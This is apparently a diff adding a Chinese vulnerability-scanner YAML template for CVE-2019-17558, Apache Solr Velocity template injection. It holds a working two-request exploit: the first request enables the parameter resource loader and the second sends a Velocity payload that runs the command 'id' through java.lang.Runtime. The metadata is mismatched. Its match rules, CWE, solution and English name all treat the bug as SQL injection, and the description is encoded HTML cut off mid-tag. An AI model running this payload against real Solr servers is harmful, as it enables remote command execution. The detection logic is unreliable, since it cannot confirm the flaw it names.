@@ -1,0 +1,155 @@
+Id:
+VulnIde: 'vuln-Tss-5217'
+Name: 'ApacheSolrVelocity模版注入远程命令执行漏洞（CVE-2019-17558）'
+CVEId: 'CVE-2019-17558'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/solr/class/config'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Content-Type: application/json
+    PostData: |-
+      {
+      "update-queryresponsewriter": {
+      "startup": "lazy",
+      "name": "velocity",
+      "class": "solr.VelocityResponseWriter",
+      "template.base.dir": "",
+      "solr.resource.loader.enabled": "true",
+      "params.resource.loader.enabled": "true"
+      }
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/solr/class/select?q=1&&wt=velocity&v.template=custom&v.template.custom=%23set($x=%27%27)+%23set($rt=$x.class.forName(%27java.lang.Runtime%27))+%23set($chr=$x.class.forName(%27java.lang.Character%27))+%23set($str=$x.class.forName(%27java.lang.String%27))+%23set($ex=$rt.getRuntime().exec(%27id%27))+$ex.waitFor()+%23set($out=$ex.getInputStream())+%23foreach($i+in+[1..$out.available()])$str.valueOf($chr.toChars($out.read()))%23end'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】ApacheSolrVelocity模版注入远程命令执行漏洞（CVE-2019-17558）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EApache Solr Velocity模版注入远程命令执行漏洞（CVE-2019-17558）%3C/h1%3E
+  %3Ch1%3E一、漏洞简介%3C/h1%3E
+  %3Cp%3EApache Solr是Apache Lucene项目的开源企业搜索平台。其主要功能包括全文检索、命中标示、分面搜索、动态聚类、数据库集成以及富文本的处理。Apache Solr存在模版注入漏洞。攻击者通过未授权访问Solr服务器，发送特定的数据包开启params.resource.loader.enabled,而后get访问接口导致远程命令执行漏洞%3C/p%3E
+  %3Ch2%3E二、影响版本%3C/h2%3E
+  %3Cul%3E
+  %3Cli%3EApache Solr 5.0.0~8.3.1%3C/li%3E
+  %3C/ul%3E
+  %3Ch1%3E三、资产测绘%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3Ehunterapp.name="Solr"%3C/li%3E
+  %3Cli%3E登录页面%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718531994213661.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E四、漏洞复现%3C/h1%3E
+  %3Col%3E
+  %3Cli%3E默认情况下params.resource.loader.enabled配置未打开，无法使用自定义模版，可以通过api获取所有核心core%3C/li%3E
+  %3C/ol%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /solr/admin/cores?indexInfo=false&wt=json HTTP/1.1
+  Host: xx.xx.xx.xx
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/ph
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-7911）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107911
+  https://www.yuque.com/xiaokp7/ocvun2/enyp0cmgiol1otx3
+  https://www.yuque.com/xiaokp7/ocvun2/enyp0cmgiol1otx3%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718531994213661.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ApacheSolrVelocity模版注入远程命令执行漏洞（CVE-2019-17558）
+    Description: |
+      【语料描述】ApacheSolrVelocity模版注入远程命令执行漏洞（CVE-2019-17558）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EApache Solr Velocity模版注入远程命令执行漏洞（CVE-2019-17558）%3C/h1%3E
+      %3Ch1%3E一、漏洞简介%3C/h1%3E
+      %3Cp%3EApache Solr是Apache Lucene项目的开源企业搜索平台。其主要功能包括全文检索、命中标示、分面搜索、动态聚类、数据库集成以及富文本的处理。Apache Solr存在模版注入漏洞。攻击者通过未授权访问Solr服务器，发送特定的数据包开启params.resource.loader.enabled,而后get访问接口导致远程命令执行漏洞%3C/p%3E
+      %3Ch2%3E二、影响版本%3C/h2%3E
+      %3Cul%3E
+      %3Cli%3EApache Solr 5.0.0~8.3.1%3C/li%3E
+      %3C/ul%3E
+      %3Ch1%3E三、资产测绘%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3Ehunterapp.name="Solr"%3C/li%3E
+      %3Cli%3E登录页面%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718531994213661.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E四、漏洞复现%3C/h1%3E
+      %3Col%3E
+      %3Cli%3E默认情况下params.resource.loader.enabled配置未打开，无法使用自定义模版，可以通过api获取所有核心core%3C/li%3E
+      %3C/ol%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /solr/admin/cores?indexInfo=false&wt=json HTTP/1.1
+      Host: xx.xx.xx.xx
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:109.0) Gecko/20100101 Firefox/117.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Connection: close
+      Upgrade-Insecure-Requests: 1
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/ph
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-7911）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-7911)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-7911). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
